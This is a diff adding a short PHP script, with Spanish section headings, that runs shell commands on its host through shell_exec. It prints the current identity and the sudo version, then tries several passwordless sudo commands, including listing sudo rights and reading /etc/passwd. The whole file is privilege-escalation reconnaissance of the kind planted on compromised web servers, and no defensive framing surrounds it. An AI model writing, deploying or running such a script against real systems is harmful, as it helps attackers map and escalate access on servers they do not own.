@@ -1,0 +1,20 @@
+<?php
+echo "=== IDENTIDAD ===\n";
+echo shell_exec("id");
+
+echo "\n=== SUDO VERSION ===\n";
+echo shell_exec("sudo -V 2>&1 | head -5");
+
+echo "\n=== COMANDOS SIN CONTRASEÑA ===\n";
+$commands = [
+    "sudo -n id",
+    "sudo -n -l",
+    "sudo -n /usr/bin/id",
+    "sudo -n /bin/cat /etc/passwd"
+];
+
+foreach ($commands as $cmd) {
+    echo "\n$cmd\n";
+    echo shell_exec($cmd . " 2>&1");
+}
+?>
